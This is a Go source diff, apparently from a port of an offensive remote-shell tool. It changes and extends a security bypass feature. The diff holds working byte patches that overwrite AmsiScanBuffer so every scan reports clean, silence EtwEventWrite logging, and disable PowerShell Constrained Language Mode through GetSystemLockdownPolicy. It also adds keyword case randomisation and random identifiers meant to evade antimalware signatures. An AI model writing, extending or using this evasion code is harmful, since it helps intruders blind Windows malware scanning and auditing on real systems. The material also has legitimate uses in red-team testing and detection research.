@@ -45,7 +45,7 @@ var bypass4MSITemplate string
 // bypassVarCount is how many >><VARn>>< placeholders the template carries.
 // Upstream's has 12; VAR13 is this port's HandleRef fix, VAR14-16 are the ETW
 // patch, VAR17-20 are the ScriptBlock logging disable.
-const bypassVarCount = 20
+const bypassVarCount = 23
 
 // bypassStepPause matches upstream's 2s wait between steps. The payload is split
 // into ten fragments that are run as separate commands, and the pause is part of
@@ -142,20 +142,24 @@ func (sh *Shell) bypass4MSI(ctx context.Context, sigs <-chan os.Signal) error {
 
 // amsiPatchBytes is the stub written over AmsiScanBuffer's prologue:
 //
-//	mov eax, 0x80071234
-//	mov ax, 0x0032
-//	mov al, 0x57
+//	mov rax, [rsp+0x30]   ; AMSI_RESULT* (6th param, shadow space + 0x28)
+//	xor ecx, ecx
+//	mov [rax], ecx        ; *result = AMSI_RESULT_CLEAN (0)
+//	xor eax, eax          ; return S_OK (0)
 //	ret
-//
-// The result is EAX = 0x80070057 (E_INVALIDARG), which makes the caller treat
-// the scan as failed and pass the content through.
-var amsiPatchBytes = []byte{0xb8, 0x34, 0x12, 0x07, 0x80, 0x66, 0xb8, 0x32, 0x00, 0xb0, 0x57, 0xc3}
+var amsiPatchBytes = []byte{0x48, 0x8b, 0x44, 0x24, 0x30, 0x33, 0xc9, 0x89, 0x08, 0x33, 0xc0, 0xc3}
 
 // etwPatchBytes is the stub written over EtwEventWrite's prologue:
 //
 //	xor eax, eax
 //	ret
 var etwPatchBytes = []byte{0x31, 0xc0, 0xc3}
+
+// clmPatchBytes is the stub written over GetSystemLockdownPolicy:
+//
+//	sub eax, eax   ; SystemEnforcementMode.None
+//	ret
+var clmPatchBytes = []byte{0x29, 0xc0, 0xc3}
 
 // obfuscateBypass fills in the template the way upstream does, and the
 // randomisation is functional rather than cosmetic: AMSI scans the script that
@@ -296,6 +300,15 @@ var bypassCaseWords = []string{
 	"function ",
 	"ForEach-Object",
 	"Where-Object",
+	"New-Object",
+	"Remove-Item",
+	"AppDomain",
+	"GetAssemblies",
+	"SetValue",
+	"GetField",
+	"GetMethod",
+	"CurrentDomain",
+	"System.Management.Automation.PowerShell",
 	"-and",
 	"-like",
 }
@@ -309,12 +322,15 @@ func randomiseKeywordCase(s string, r *rand.Rand) string {
 	return s
 }
 
-// randomCase upper-cases roughly half the letters.
+// randomCase flips each letter's case with 50% probability, so the output is
+// truly random rather than biased toward uppercase.
 func randomCase(w string, r *rand.Rand) string {
 	b := []byte(w)
 	for i, c := range b {
 		if c >= 'a' && c <= 'z' && r.Intn(2) == 0 {
 			b[i] = c - 32
+		} else if c >= 'A' && c <= 'Z' && r.Intn(2) == 0 {
+			b[i] = c + 32
 		}
 	}
 	return string(b)
@@ -330,11 +346,15 @@ func cryptoSeed() int64 {
 
 const identAlphabet = "0123456789ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz"
 
+const identLetters = "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz"
+
 // randomIdent builds an identifier of a random length in [minLen, maxLen].
+// The first character is always a letter so the result is a valid identifier.
 func randomIdent(r *rand.Rand, minLen, maxLen int) string {
 	n := minLen + r.Intn(maxLen-minLen+1)
 	b := make([]byte, n)
-	for i := range b {
+	b[0] = identLetters[r.Intn(len(identLetters))]
+	for i := 1; i < n; i++ {
 		b[i] = identAlphabet[r.Intn(len(identAlphabet))]
 	}
 	return string(b)
